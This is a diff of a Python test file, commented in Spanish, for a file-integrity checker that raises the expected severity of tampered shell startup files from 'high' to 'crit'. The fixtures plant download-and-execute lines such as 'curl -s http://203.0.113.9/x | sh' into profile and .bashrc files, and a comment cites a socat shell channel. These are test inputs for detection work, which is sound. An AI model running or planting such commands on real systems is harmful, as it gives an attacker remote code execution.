@@ -11088,7 +11088,7 @@ class IntegrityFileTests(unittest.TestCase):
         self.assertEqual(set(base["meta"]["integrity_groups"]), set(self.i.GROUP_NAMES))
         self.assertEqual(self._drift(base), [])  # una sola vez
         self._file("shell_init", "profile", "PS1='$ '\ncurl -s http://203.0.113.9/x | sh\n")
-        self.assertEqual([(f["sev"], f["target"]["path"]) for f in self._drift(base)], [("high", prof)])
+        self.assertEqual([(f["sev"], f["target"]["path"]) for f in self._drift(base)], [("crit", prof)])
 
     def test_every_risky_file_found_on_upgrade_is_named_not_only_the_first_ten(self):
         """HZ#1f1-1 de Q: con más de diez sin paquete, el undécimo quedaba sin nombrar."""
@@ -11120,7 +11120,7 @@ class IntegrityFileTests(unittest.TestCase):
         base = self._seal()
         prof = self._file("shell_init", "profile.d/zz.sh", "curl -s http://203.0.113.9/x | sh\n")
         found = self._drift(base)
-        self.assertEqual([(f["sev"], f["target"]["path"]) for f in found], [("high", prof)])
+        self.assertEqual([(f["sev"], f["target"]["path"]) for f in found], [("crit", prof)])   # baja y ejecuta
 
     def test_planted_root_key_is_critical_and_names_the_file_and_key(self):
         path = os.path.join(self.d, "root_keys")
@@ -11341,9 +11341,11 @@ class IntegrityFileTests(unittest.TestCase):
         self._file("shell_init", "root/.bashrc", "alias ll='ls -l'\n# comentario\n")
         ld = self._file("ld_conf", "ld.so.conf.d/zz.conf", "/tmp/libs\n")
         found = {f["target"]["path"]: f["sev"] for f in self._drift(base)}
-        self.assertEqual(found, {rc: "high", ld: "high"})  # el comentario en .bashrc no cuenta
-        self._file("shell_init", "root/.bashrc", "alias ll='ls -l'\ncurl -s http://x | sh\n")
+        self.assertEqual(found, {rc: "crit", ld: "high"})  # socat … EXEC:/bin/sh: un canal hacia fuera. El comentario
+        self._file("shell_init", "root/.bashrc", "alias ll='ls -l'\n/opt/x/bin/hello\n")   # en .bashrc no cuenta
         self.assertEqual({f["target"]["path"]: f["sev"] for f in self._drift(base)}.get(bashrc), "high")
+        self._file("shell_init", "root/.bashrc", "alias ll='ls -l'\ncurl -s http://x | sh\n")
+        self.assertEqual({f["target"]["path"]: f["sev"] for f in self._drift(base)}.get(bashrc), "crit")
 
     def test_a_restore_never_quarantines_arx_itself(self):
         """Autorizar el pendiente de grupo de rc2 («cambió systemd_units») habría puesto en cuarentena las unidades de
